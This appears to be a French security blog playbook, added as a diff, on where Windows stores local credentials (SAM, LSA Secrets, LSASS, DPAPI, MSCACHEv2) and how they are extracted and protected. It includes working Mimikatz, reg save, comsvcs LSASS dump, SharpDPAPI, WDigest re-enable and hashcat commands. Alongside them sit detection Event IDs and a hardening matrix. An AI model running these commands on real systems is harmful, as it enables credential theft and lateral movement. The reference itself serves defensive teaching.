@@ -1,0 +1,391 @@
+---
+title: 'Windows Local Credentials : Magasins, Ruches et Extraction'
+date: '01-11-2026'
+tags:
+  [
+    'Windows Internals',
+    'LSASS',
+    'SAM',
+    'LSA Secrets',
+    'DPAPI',
+    'Credential Guard',
+    'RunAsPPL',
+    'MSCACHEv2',
+    'Mimikatz',
+    'Défense',
+  ]
+category: 'playbooks'
+lang: 'fr'
+description: 'Référence technique sur les magasins de credentials locaux Windows : ruches de registre, SAM, LSA Secrets, LSASS, DPAPI, MSCACHEv2, protections modernes et matrice de durcissement.'
+---
+
+## Introduction
+
+Dès qu'un attaquant obtient des droits d'administrateur local sur une machine Windows, son objectif est d'extraire du matériel d'authentification : hashs NT, mots de passe en clair, tickets Kerberos, clés DPAPI. Ce matériel permet ensuite des mouvements latéraux vers d'autres machines ou vers le domaine.
+
+Ce playbook couvre :
+
+- **Où résident les secrets** sur le disque et en mémoire
+- **Comment les extraire** avec les outils courants
+- **Quelles protections** bloquent l'extraction et comment elles fonctionnent
+
+Ce document est la base de compréhension pour tous les writeups Windows et Active Directory.
+
+### Résumé exécutif
+
+- Les secrets Windows sont presque toujours répartis entre le disque et la mémoire : ce document explique la frontière entre les deux.
+- La clé essentielle pour extraire des credentials locaux est la paire `SYSTEM + SAM` ou `SYSTEM + SECURITY`.
+- `LSASS` est le point de convergence des sessions actives, des tickets Kerberos et parfois des mots de passe en clair.
+- Les protections modernes ne suppriment pas les risques, elles déplacent le point de compromission : disque, mémoire, cache, ou hyperviseur.
+- La défense la plus efficace ne se fait pas au niveau d’un outil isolé, mais via une posture de protection combinée : RunAsPPL, Credential Guard, LAPS, PAW, HVCI et réduction du blast radius.
+
+> Ce playbook est conçu comme une carte mentale : il ne suffit pas de mémoriser des commandes, il faut comprendre où résident les secrets et quelles protections les bloquent ou les déplacent.
+
+Référence : [Microsoft Learn - Credentials Processes in Windows Authentication](https://learn.microsoft.com/en-us/windows-server/security/windows-authentication/credentials-processes-in-windows-authentication)
+
+---
+
+## I. Les Ruches de Registre : SYSTEM, SAM et SECURITY
+
+Avant de parler des magasins de credentials, il faut comprendre où ils vivent physiquement. Sous Windows, une **ruche** (hive) est un fichier binaire stocké sur le disque qui représente une branche complète du registre. Ces fichiers sont chargés en mémoire par le noyau au démarrage, et le noyau les verrouille : il est impossible de les copier directement avec un simple `copy` pendant que Windows tourne.
+
+Les trois ruches critiques pour l'extraction de credentials sont :
+
+| Ruche        | Fichier sur disque                    | Contenu                                                                                      | Pourquoi c'est critique                                            |
+| ------------ | ------------------------------------- | -------------------------------------------------------------------------------------------- | ------------------------------------------------------------------ |
+| **SYSTEM**   | `C:\Windows\System32\config\SYSTEM`   | Les 4 sous-clés (`JD`, `Skew1`, `GBG`, `Data`) qui permettent de reconstituer la **BootKey** | Sans elle, impossible de déchiffrer SAM ou SECURITY                |
+| **SAM**      | `C:\Windows\System32\config\SAM`      | Comptes locaux + leurs hashs NT chiffrés par la BootKey                                      | Donne accès aux hashs NT des comptes locaux (Administrateur, etc.) |
+| **SECURITY** | `C:\Windows\System32\config\SECURITY` | LSA Secrets + MSCACHEv2 chiffrés par la BootKey                                              | Mots de passe de services, compte machine, credentials en cache    |
+
+### La règle des deux ruches
+
+Pour extraire quoi que ce soit, il faut **toujours** les deux :
+
+```
+SYSTEM  →  fournit la BootKey  →  déchiffre  →  SAM  (hashs NT locaux)
+SYSTEM  →  fournit la BootKey  →  déchiffre  →  SECURITY  (LSA Secrets + MSCACHEv2)
+```
+
+SYSTEM seul ne donne rien. SAM ou SECURITY seuls ne donnent rien. Les deux ensemble donnent tout.
+
+> [!IMPORTANT]
+> À retenir : les ruches de registre ne sont pas de simples fichiers de configuration ; elles sont le “stockage fondamental” de l’identité locale. sans la clé système, l’analyse des hashes ou des secrets reste une coquille vide.
+
+### Contourner le verrou noyau
+
+Le noyau interdit la copie directe de ces fichiers pendant l'exécution. Deux techniques courantes :
+
+```bash
+# Technique 1 : Volume Shadow Copy (copie à partir d'un instantané)
+vssadmin create shadow /for=C:
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\temp\sam.bak
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\temp\system.bak
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SECURITY C:\temp\security.bak
+
+# Technique 2 : reg.exe (requiert SeBackupPrivilege)
+reg.exe save hklm\sam C:\temp\sam.save
+reg.exe save hklm\system C:\temp\system.save
+reg.exe save hklm\security C:\temp\security.save
+```
+
+Une fois les fichiers copiés, on les analyse hors ligne avec Impacket :
+
+```bash
+impacket-secretsdump -sam sam.save -system system.save -security security.save LOCAL
+```
+
+---
+
+## II. Cartographie des Magasins de Credentials
+
+Windows stocke les credentials dans sept emplacements distincts. Chacun a une portée et une méthode d'extraction différente.
+
+| Magasin                | Contenu                                                                 | Emplacement                                | Persistance                             |
+| ---------------------- | ----------------------------------------------------------------------- | ------------------------------------------ | --------------------------------------- |
+| **SAM**                | Hashs NT des comptes locaux                                             | `config\SAM` (registre)                    | Disque, propre à la machine             |
+| **LSASS**              | Hashs NT, tickets Kerberos, mots de passe en clair (WDigest), tokens    | Mémoire vive (`lsass.exe`)                 | Éphémère, perdu à l'arrêt               |
+| **LSA Secrets**        | Mots de passe de services, compte machine `$`, clés DPAPI               | `config\SECURITY` (registre)               | Disque, accessible SYSTEM seulement     |
+| **DPAPI Utilisateur**  | MasterKeys protégeant les mots de passe de navigateurs, cookies, tokens | `%APPDATA%\Microsoft\Protect\<SID>\`       | Disque, lié au mot de passe utilisateur |
+| **DPAPI Système**      | MasterKeys pour les certificats machine, tâches planifiées              | `%SystemRoot%\System32\Microsoft\Protect\` | Disque, indépendant des utilisateurs    |
+| **Credential Manager** | Mots de passe RDP, partages SMB, applications Web enregistrés           | `%LOCALAPPDATA%\Microsoft\Vault\`          | Disque, par profil utilisateur          |
+| **MSCACHEv2 (DCC2)**   | Hashs de domaine pour connexion hors ligne (sans DC)                    | `config\SECURITY` (`Cache\NL$X`)           | Disque, 10 entrées max par défaut       |
+
+---
+
+## III. SAM : Les Comptes Locaux
+
+La SAM (Security Account Manager) stocke les comptes locaux de la machine. Pour chaque compte, elle conserve le **hash NT** : le condensat MD4 du mot de passe en UTF-16LE. Ce hash est directement réutilisable en Pass-the-Hash contre des services NTLM.
+
+Les hashs dans la SAM sont chiffrés par la BootKey (extraite de la ruche SYSTEM). L'algorithme de chiffrement dépend de la version de Windows : RC4 sur les systèmes antérieurs à Windows 10 1607, AES-128 sur les systèmes modernes. Dans les deux cas, Impacket et Mimikatz gèrent le déchiffrement automatiquement.
+
+```powershell
+# Extraction en direct avec Mimikatz (requiert SYSTEM ou SeDebugPrivilege)
+privilege::debug
+token::elevate
+lsadump::sam
+```
+
+> [!NOTE]
+> Le hash NT d'un compte local `Administrateur` peut être réutilisé directement sur n'importe quelle autre machine du parc qui a le **même mot de passe administrateur local**. C'est pourquoi LAPS (rotation automatique des mots de passe locaux) est une mesure défensive fondamentale.
+
+---
+
+## IV. LSA Secrets : Les Secrets du Système
+
+Les LSA Secrets sont des entrées spéciales dans la ruche SECURITY, accessibles uniquement par le compte SYSTEM. Ils contiennent des données critiques au fonctionnement de la machine dans le domaine.
+
+| Identifiant              | Contenu                                                     | Impact offensif                               |
+| ------------------------ | ----------------------------------------------------------- | --------------------------------------------- |
+| **`_SC_<NomDuService>`** | Mot de passe en clair d'un compte de service Windows        | Compromission directe du compte de service    |
+| **`DefaultPassword`**    | Mot de passe en clair de la session configurée en Autologon | Credentials en clair sans cassage             |
+| **`$MACHINE.ACC`**       | Hash NT du compte machine dans l'AD (`NOMMACHINE$`)         | Permet de forger des tickets Kerberos machine |
+| **`NL$KM`**              | Clé de chiffrement des credentials en cache                 | Indispensable pour déchiffrer MSCACHEv2       |
+| **`DPAPI_SYSTEM`**       | Clé racine DPAPI de la machine                              | Déchiffre les MasterKeys des services système |
+
+```powershell
+# Extraction en direct avec Mimikatz
+privilege::debug
+token::elevate
+lsadump::secrets
+```
+
+---
+
+## V. LSASS : La Mémoire Vive
+
+`lsass.exe` (Local Security Authority Subsystem Service) est le processus central de l'authentification Windows. Pour que le Single Sign-On fonctionne (accéder à des ressources réseau sans retaper son mot de passe), LSASS charge plusieurs modules en mémoire, appelés **SSPs** (Security Support Providers), qui conservent les credentials des sessions actives.
+
+### Les SSPs et ce qu'ils stockent
+
+| Module         | Protocole   | Ce qui est stocké en mémoire           |
+| -------------- | ----------- | -------------------------------------- |
+| `msv1_0.dll`   | NTLM        | Hashs NT des sessions interactives     |
+| `kerberos.dll` | Kerberos    | TGT, TGS, clés de session AES/RC4      |
+| `wdigest.dll`  | HTTP Digest | **Mots de passe en clair** si réactivé |
+| `tspkg.dll`    | RDP/CredSSP | Credentials en clair temporaires       |
+| `cloudap.dll`  | Entra ID    | Primary Refresh Token (PRT)            |
+
+### WDigest : le danger à connaître
+
+Référence : [RFC 2617 - HTTP Digest Authentication](https://datatracker.ietf.org/doc/html/rfc2617)
+
+WDigest est un protocole d'authentification conçu pour le web (HTTP Digest, RFC 2617). Son fonctionnement est différent de NTLM : au lieu de signer un challenge avec un hash, il calcule un condensat MD5 à partir du mot de passe en clair. Le serveur web envoie un challenge, le client répond avec `MD5(utilisateur:realm:mot_de_passe)`. Ce calcul nécessite le mot de passe original, pas un hash.
+
+> Le point clé n’est pas seulement “WDigest existe”, mais qu’il peut transformer une session active en exposition de mot de passe clair pour un attaquant déjà SYSTEM. C’est un exemple parfait de la différence entre “hash NT” et “credential material exploitable en clair”.
+
+Pour pouvoir répondre à n'importe quel challenge HTTP Digest à tout moment sans redemander le mot de passe à l'utilisateur, `wdigest.dll` conservait donc le mot de passe en clair dans la mémoire de LSASS. Tant que la session était active, le mot de passe était lisible en mémoire.
+
+Microsoft a désactivé ce comportement par défaut à partir de Windows 8.1 et Server 2012 R2 en ajoutant la valeur de registre `UseLogonCredential = 0`. Un attaquant avec des droits SYSTEM peut le réactiver :
+
+```powershell
+# Réactiver WDigest (les prochaines connexions stockeront les mots de passe en clair)
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" /v UseLogonCredential /t REG_DWORD /d 1 /f
+```
+
+Après la prochaine connexion d'un utilisateur, son mot de passe sera récupérable en clair avec `sekurlsa::wdigest`. C'est une technique de **credential persistence** : l'attaquant qui a déjà accès SYSTEM modifie le registre, attend qu'un utilisateur (idéalement admin de domaine) se connecte, puis récupère son mot de passe en clair sans avoir à casser quoi que ce soit.
+
+### Extraction de LSASS
+
+```powershell
+# Méthode 1 : LOLBin comsvcs.dll
+# Récupérer le PID de lsass avec : Get-Process lsass
+rundll32.exe C:\windows\system32\comsvcs.dll, #24 <LSASS_PID> C:\temp\lsass.dmp full
+
+# Méthode 2 : ProcDump (Sysinternals)
+procdump.exe -accepteula -ma lsass.exe C:\temp\lsass.dmp
+
+# Parsing hors ligne sous Linux
+pypykatz lsa minidump lsass.dmp
+```
+
+```powershell
+# Extraction en direct avec Mimikatz
+privilege::debug
+sekurlsa::logonpasswords
+sekurlsa::tickets
+```
+
+> [!WARNING]
+> L'accès à la mémoire de LSASS requiert `SeDebugPrivilege`. Toute tentative génère un Event ID 10 Sysmon sur les systèmes surveillés.
+
+---
+
+## VI. Protections de LSASS
+
+### RunAsPPL (LSA Protection)
+
+Référence : [Microsoft Learn - Configuring Additional LSA Protection](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/configuring-additional-lsa-protection)
+
+#### Le mécanisme PPL
+
+Le noyau Windows attribue à chaque processus un niveau de protection stocké dans la structure interne `EPROCESS`, dans un champ appelé `Protection`. Ce champ contient deux valeurs : le **type** (Protected Process ou Protected Process Light) et le **niveau** (qui peut être `Lsa`, `Windows`, `Antimalware`, etc.).
+
+Quand un processus tente d'ouvrir un handle vers `lsass.exe` via `NtOpenProcess`, le noyau compare les niveaux de protection des deux processus. Si `lsass.exe` est marqué PPL et que le processus appelant n'a pas un niveau de protection supérieur ou égal, le noyau refuse et retourne `ACCESS_DENIED`. Ce refus s'applique **même au compte SYSTEM avec `SeDebugPrivilege`** : le noyau ne tient pas compte des privilèges ici, il compare uniquement les niveaux PPL.
+
+Résultat : Mimikatz, ProcDump et tous les outils standards sont bloqués dès qu'ils tentent d'ouvrir un handle vers LSASS avec les droits de lecture mémoire.
+
+```powershell
+# Vérifier si RunAsPPL est activé
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL
+# 0x1 = activé, clé absente ou 0x0 = désactivé
+```
+
+> [!IMPORTANT]
+> Depuis Windows 11 22H2, RunAsPPL est activé par défaut sur les nouvelles installations.
+
+#### Bypass : BYOVD (Bring Your Own Vulnerable Driver)
+
+Référence : [LOLDrivers - Living Off The Land Drivers Database](https://www.loldrivers.io/)
+
+La protection PPL est gérée par le noyau, mais le noyau lui-même n'est pas protégé contre les pilotes. Un pilote (driver) s'exécute au niveau du noyau avec les droits les plus élevés du système. Si un pilote est vulnérable à une écriture arbitraire en mémoire noyau, un attaquant peut s'en servir pour localiser la structure `EPROCESS` de `lsass.exe` et écraser son champ `Protection` avec `0x00`, rétrogradant LSASS en processus ordinaire.
+
+L'attaquant n'a pas besoin d'un pilote malveillant : il suffit d'un pilote légitime, signé par une autorité reconnue, mais qui contient une vulnérabilité connue. Des bases comme LOLDrivers répertorient ces pilotes vulnérables.
+
+La contre-mesure est **HVCI** (Hypervisor-Protected Code Integrity) couplé à la **Microsoft Vulnerable Driver Blocklist** : HVCI empêche le chargement de pilotes dont la signature ou l'intégrité ne correspond pas, et la blocklist interdit explicitement les pilotes connus pour être abusés.
+
+### Credential Guard (VBS)
+
+Credential Guard va plus loin que RunAsPPL. Elle déplace les clés secrètes NTLM et Kerberos **hors de `lsass.exe`** vers un processus isolé (`LSAIso.exe`) protégé par l'hyperviseur. Même si un attaquant compromet intégralement le noyau Windows, il ne peut pas accéder à la mémoire de `LSAIso.exe`.
+
+**Ce que Credential Guard ne protège pas :**
+
+- Les hashs de domaine en cache (MSCACHEv2) sur disque
+- La SAM et les LSA Secrets sur disque
+- Les MasterKeys DPAPI utilisateur
+- Les credentials saisis après la compromission (keylogger)
+
+> [!NOTE]
+> En pratique, Credential Guard réduit le risque de vol de credentials en mémoire, mais il ne supprime pas les chemins alternatifs : disque, cache, DPIAPI, outils de capture ou accès utilisateur compromis. La sécurité ne consiste pas à “bloquer un seul vecteur”, mais à rendre chaque couche plus coûteuse à exploiter.
+
+---
+
+## VII. DPAPI : Les Mots de Passe des Applications
+
+DPAPI (Data Protection API) est le système natif de Windows pour chiffrer des données sensibles. Les navigateurs (Chrome, Edge, Brave), le Credential Manager et de nombreuses applications l'utilisent pour stocker leurs mots de passe.
+
+### Comment ça fonctionne
+
+DPAPI fonctionne en couches :
+
+```
+Mot de passe navigateur (en clair)
+        │
+        ▼  chiffré par
+Clé symétrique éphémère (AES-256)
+        │
+        ▼  chiffrée par
+MasterKey DPAPI  (fichier dans %APPDATA%\Microsoft\Protect\<SID>\)
+        │
+        ▼  chiffrée par
+Dérivée du mot de passe utilisateur (compte local)
+    OU  clé de sauvegarde du DC (compte domaine)
+    OU  secret LSA DPAPI_SYSTEM (compte SYSTEM)
+```
+
+La MasterKey est la pièce centrale. Elle est protégée différemment selon le contexte :
+
+- **Compte local** : dérivée du mot de passe utilisateur. Si le mot de passe est réinitialisé par un admin sans connaître l'ancien, les MasterKeys existantes sont perdues.
+- **Compte de domaine** : une copie est envoyée chiffrée au DC via le protocole MS-BKRP. Le DC peut la restituer si nécessaire.
+- **Compte SYSTEM** : protégée par le secret LSA `DPAPI_SYSTEM`.
+
+> [!WARNING]
+> Si un attaquant exfiltre la clé privée DPAPI de sauvegarde du domaine (via DCSync ou accès à `ntds.dit`), il peut déchiffrer les MasterKeys de **tous les utilisateurs du domaine** hors ligne, et accéder à tous leurs mots de passe de navigateurs et cookies de session.
+
+### Cibles principales
+
+- **Chrome/Edge/Brave** : la clé maîtresse AES de la base `Login Data` est chiffrée par DPAPI dans `Local State`
+- **Credential Manager** : profils RDP (`TERMSRV/*`), partages SMB, clés privées de certificats
+- **Clients VPN et Wi-Fi** : mots de passe pré-partagés d'entreprise
+
+```powershell
+# Extraction avec SharpDPAPI (compte domaine, avec clé de sauvegarde DC)
+SharpDPAPI.exe masterkeys /pvk:domain_backup.pvk
+SharpDPAPI.exe chrome /pvk:domain_backup.pvk
+
+# Extraction avec Mimikatz (session active, contexte utilisateur)
+privilege::debug
+sekurlsa::dpapi
+vault::cred
+vault::list
+```
+
+---
+
+## VIII. MSCACHEv2 : Les Credentials Domaine en Cache
+
+Quand un portable d'entreprise est utilisé hors réseau (sans accès au contrôleur de domaine), Windows doit pouvoir valider la connexion de l'utilisateur localement. Pour ça, il met en cache les dernières credentials de domaine sous forme de hashs **MSCACHEv2** (aussi appelés DCC2).
+
+### Structure du hash
+
+```
+Hash_NT   = MD4(mot_de_passe)
+MSCACHEv2 = PBKDF2(HMAC-SHA1, Hash_NT, nom_utilisateur_minuscule, 10240 itérations)
+```
+
+Les 10 240 itérations de PBKDF2 rendent le cassage par brute-force très lent comparé à un hash NT classique. Le nom d'utilisateur sert de sel : impossible d'utiliser des rainbow tables.
+
+### PtH impossible : la différence fondamentale avec un hash NT
+
+| Caractéristique                 | Hash NT                                         | Hash MSCACHEv2                                   |
+| ------------------------------- | ----------------------------------------------- | ------------------------------------------------ |
+| **Pass-the-Hash**               | Oui, directement réutilisable sur le réseau     | Non, aucun protocole réseau n'accepte DCC2       |
+| **Pass-the-Ticket**             | Oui (overpass-the-hash)                         | Non                                              |
+| **Seule exploitation possible** | Réutilisation réseau ou cassage hors ligne      | Cassage hors ligne obligatoire                   |
+| **Vitesse GPU (RTX 4090)**      | Dizaines de milliards/sec (Hashcat mode `1000`) | Quelques centaines de milliers/sec (mode `2100`) |
+
+```bash
+# Format extrait par Impacket
+$DCC2$10240#administrateur#a6458d929b9e678385f8c057ff746146
+
+# Cassage hors ligne
+hashcat -m 2100 dcc2.txt rockyou.txt -r rules/best64.rule
+```
+
+---
+
+## IX. Credential Manager
+
+Le Gestionnaire d'identification stocke les credentials que l'utilisateur a choisi d'enregistrer manuellement : profils RDP, partages réseau SMB, applications.
+
+```powershell
+# Lister les credentials enregistrés
+cmdkey /list
+
+# Extraction avec Mimikatz
+privilege::debug
+vault::cred
+vault::list
+```
+
+Les entrées sont chiffrées par les MasterKeys DPAPI de l'utilisateur. Avec les droits SYSTEM et les MasterKeys déchiffrées, tout est accessible.
+
+---
+
+## X. Télémétrie : Event IDs à Connaître
+
+| Vecteur d'attaque                       | Source           | Event ID               | Signal clé                                                                        |
+| --------------------------------------- | ---------------- | ---------------------- | --------------------------------------------------------------------------------- |
+| Accès mémoire LSASS                     | Sysmon           | **10** (ProcessAccess) | `TargetImage` = `lsass.exe`, `GrantedAccess` = `0x1010` ou `0x1410`               |
+| Dump via comsvcs.dll                    | Sysmon / Sécu    | **1** / **4688**       | Ligne de commande : `rundll32*comsvcs*#24*`                                       |
+| Export ruches registre                  | Sysmon / Sécu    | **1** / **4688**       | `reg*save*hklm\sam*` ou `reg*save*hklm\system*`                                   |
+| Shadow Copy pour contourner verrous     | Sysmon / Sécu    | **1** / **4688**       | `vssadmin*create*shadow*`                                                         |
+| Chargement de driver vulnérable (BYOVD) | Système / Sysmon | **7045** / **6**       | Nouveau service de type pilote, hash sur [LOLDrivers](https://www.loldrivers.io/) |
+| Privilège SeDebug attribué              | Sécurité         | **4672**               | `SeDebugPrivilege` sur un compte non-administrateur                               |
+
+---
+
+## XI. Matrice de Durcissement
+
+| Mesure                          | Ce que ça bloque                                                              | Comment l'activer                                                                             |
+| ------------------------------- | ----------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------- |
+| **Credential Guard (VBS)**      | Vol des hashs NT et tickets Kerberos depuis LSASS, même avec accès noyau      | GPO : `Device Guard > Activer la sécurité basée sur la virtualisation` avec verrouillage UEFI |
+| **RunAsPPL**                    | ProcDump, Mimikatz standard, accès direct LSASS sans BYOVD                    | `HKLM\SYSTEM\...\Lsa\RunAsPPL = 1`                                                            |
+| **Windows LAPS**                | Mouvement latéral via hash NT administrateur local réutilisé sur tout le parc | Déploiement via GPO ou Intune, rotation automatique                                           |
+| **Groupe Protected Users (AD)** | Mise en cache NTLM, WDigest, chiffrement faible Kerberos (DES/RC4)            | Ajouter les comptes sensibles au groupe `Protected Users` dans l'AD                           |
+| **Modèle de Tiering (PAW)**     | Dépôt de credentials Tier 0 sur des machines Tier 2 compromettables           | Interdire aux admins de domaine toute connexion sur des postes de travail                     |
+| **HVCI + Driver Blocklist**     | Bypass PPL via pilotes vulnérables (BYOVD)                                    | `Intégrité de la mémoire` dans les paramètres Windows Security                                |
+| **Désactivation WDigest**       | Mots de passe en clair dans LSASS                                             | `HKLM\...\WDigest\UseLogonCredential = 0`                                                     |
+
+---
+
+_Writeup rédigé par **W4ln3t**_
